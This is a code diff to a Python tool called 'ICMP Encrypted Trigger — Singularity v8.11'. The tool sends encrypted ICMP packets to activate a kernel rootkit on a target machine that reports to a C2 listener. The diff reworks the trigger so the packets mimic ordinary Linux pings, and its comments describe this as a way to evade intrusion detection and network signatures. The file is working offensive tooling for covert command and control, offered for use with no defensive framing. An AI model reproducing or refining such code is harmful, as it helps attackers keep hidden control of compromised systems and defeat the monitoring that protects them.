@@ -1,11 +1,14 @@
 #!/usr/bin/env python3
-"""ICMP Encrypted Trigger — Singularity v5
-Sends ICMP echo seq=1337 with chacha20-encrypted payload.
-Payload on wire: [12B nonce][12B ct] where ct = chacha20("SINGTRIG" + ts_low32, TRIGGER_SECRET).
-No plaintext signature — IDS-safe. Timestamp window ±30s (anti-replay).
+"""ICMP Encrypted Trigger — Singularity v8.11 (F12)
+Sends a 56-byte ICMP echo that is indistinguishable from a standard Linux ping.
+Trigger marker: ICMP ID == NCH_ICMP_ID (sha256(TRIGGER_SECRET+"id")[:2] uint16).
+Payload: [8B timestamp][12B nonce][12B ct][24B random pad]
+  ct = chacha20("SINGTRIG" + ts_low32, TRIGGER_SECRET, nonce).
+No plaintext signature, no fixed seq range — IDS-safe. Timestamp window ±30s (anti-replay).
 
-Secret comes from config.mk TRIGGER_SECRET (must match module build).
+Secret and ID come from config.mk TRIGGER_SECRET (must match module build).
 """
+import hashlib
 import socket, struct, sys, time, os, random
 try:
     import secrets as _sec
@@ -26,12 +29,10 @@ TS_WINDOW = 30
 TRIGGER_SECRET = os.environ.get("TRIGGER_SECRET", "singtrig-dev-secret-32-bytes-ok!").encode()
 assert len(TRIGGER_SECRET) == 32, "TRIGGER_SECRET must be exactly 32 bytes"
 
-# seq base is config.mk ICMP_MAGIC_SEQ (default 1337). v8.6 (T2): the
-# kernel accepts a WINDOW above the base; we send base + (ts % WINDOW)
-# so the on-wire seq varies per packet instead of a constant that any
-# NIDS rules on. Must match TRIGGER_SEQ_WINDOW in modules/icmp.c.
-MAGIC_SEQ = int(os.environ.get("ICMP_MAGIC_SEQ", "1337"))
-SEQ_WINDOW = int(os.environ.get("TRIGGER_SEQ_WINDOW", "256"))
+# F12: ICMP ID is the magic marker — derived from TRIGGER_SECRET at build time.
+# sha256(secret[:32] + b"id")[:2] interpreted as big-endian uint16.
+# Must match NCH_ICMP_ID baked into the kernel module.
+NCH_ICMP_ID = int(hashlib.sha256(TRIGGER_SECRET[:32] + b'id').hexdigest()[:4], 16)
 
 
 def rotl32(x, n):
@@ -69,16 +70,21 @@ def chacha20_xor(buf, key, nonce):
 
 
 def make_payload():
+    # F12: 56-byte payload matching standard Linux ping format.
+    # bytes  0- 7: 8-byte timestamp (tv_sec uint32 LE + tv_usec uint32 LE)
+    # bytes  8-19: 12-byte ChaCha20 nonce
+    # bytes 20-31: 12-byte ChaCha20 ciphertext  (SINGTRIG + ts_low32)
+    # bytes 32-55: 24 random bytes padding
+    now = time.time()
+    ts_sec = int(now)
+    ts_usec = int((now % 1) * 1_000_000)
+    ts_bytes = struct.pack('<II', ts_sec, ts_usec)   # 8 bytes: standard timeval (LE)
     nonce = os.urandom(12)
-    ts = int(time.time()) & 0xffffffff
-    pt = MAGIC + struct.pack(">I", ts)
+    ts_low32 = ts_sec & 0xffffffff
+    pt = MAGIC + struct.pack(">I", ts_low32)
     ct = chacha20_xor(pt, TRIGGER_SECRET, nonce)
-    encrypted = nonce + ct
-    # Random padding (16-48 bytes) to vary packet size and defeat
-    # fingerprinting on fixed 24-byte ICMP payloads.
-    # Kernel hook_icmp_rcv only reads the first 24 bytes (payload_len >= 24).
-    padding = os.urandom(random.randint(16, 48))
-    return encrypted + padding
+    padding = os.urandom(24)
+    return ts_bytes + nonce + ct + padding              # exactly 56 bytes
 
 
 def calculate_checksum(data):
@@ -111,18 +117,17 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
         return False
 
     print("[*] Target: {}".format(target_ip))
-    print("[*] Magic sequence: {} (chacha20 payload, no plaintext signature)".format(MAGIC_SEQ))
+    print("[*] ICMP ID: 0x{:04x} (magic marker, matches module NCH_ICMP_ID)".format(NCH_ICMP_ID))
     print("[*] Sending {} packets with interval of {}s".format(count, interval))
     print()
 
     success_count = 0
     for i in range(count):
         try:
-            # v8.6 (T8): random echo id (time-derived id was a verifiable
-            # per-packet fingerprint) and windowed seq (T2).
-            pid = random.randint(1, 0xffff)
-            seq = MAGIC_SEQ + _randbelow(SEQ_WINDOW)
-            packet = create_icmp_packet(pid, seq)
+            # F12: ICMP ID == NCH_ICMP_ID is the trigger marker.
+            # seq is random(1,65534) — looks like a standard ping counter.
+            seq = random.randint(1, 65534)
+            packet = create_icmp_packet(NCH_ICMP_ID, seq)
             sock.sendto(packet, (target_ip, 0))
             print("[+] Packet {}/{} sent [{} bytes]".format(i+1, count, len(packet)))
             success_count += 1
@@ -157,11 +162,10 @@ Arguments:
 Options:
     -c, --count N   Number of packets to send (default: 3)
     -i, --interval  Inter-packet interval in seconds (default: 1.0)
-    -s, --seq N     ICMP sequence base (overrides ICMP_MAGIC_SEQ env, default: 1337)
     -h, --help      Show this msg
 
-Payload is chacha20-encrypted (seq + nonce + ciphertext); a plaintext
-signature never appears on the wire.
+Payload is 56 bytes: [8B timestamp][12B nonce][12B ct][24B pad] — matches
+standard Linux ping. ICMP ID carries the magic marker; no fixed seq range.
 
 Examples:
     sudo {} 192.168.1.100
@@ -170,7 +174,7 @@ Examples:
 Prerequisites:
     1. rootkit loaded on the target machine
     2. listener running on the C2 port (default 8443)
-    3. TRIGGER_SECRET / ICMP_MAGIC_SEQ matching the module build
+    3. TRIGGER_SECRET matching the module build (NCH_ICMP_ID is derived from it)
     """.format(sys.argv[0], sys.argv[0], sys.argv[0]))
 
 
@@ -182,7 +186,6 @@ def main():
     target_ip = sys.argv[1]
     count = 3
     interval = 1.0
-    seq_override = None
 
     i = 2
     while i < len(sys.argv):
@@ -205,16 +208,6 @@ def main():
                 except ValueError:
                     print("[!] Invalid value for interval: {}".format(sys.argv[i + 1]))
                     sys.exit(1)
-        if sys.argv[i] in ['-s', '--seq']:
-            if i + 1 < len(sys.argv):
-                try:
-                    seq_override = int(sys.argv[i + 1])
-                    i += 2
-                    continue
-                except ValueError:
-                    print("[!] Invalid value for seq: {}".format(sys.argv[i + 1]))
-                    sys.exit(1)
-
         print("[!] Unknown option: {}".format(sys.argv[i]))
         sys.exit(1)
 
@@ -225,10 +218,6 @@ def main():
     if interval < 0.1 or interval > 10.0:
         print("[!] Interval must be between 0.1 and 10.0 seconds")
         sys.exit(1)
-    if seq_override is not None:
-        global MAGIC_SEQ
-        MAGIC_SEQ = seq_override
-
 
     success = send_magic_trigger(target_ip, count, interval)
     sys.exit(0 if success else 1)
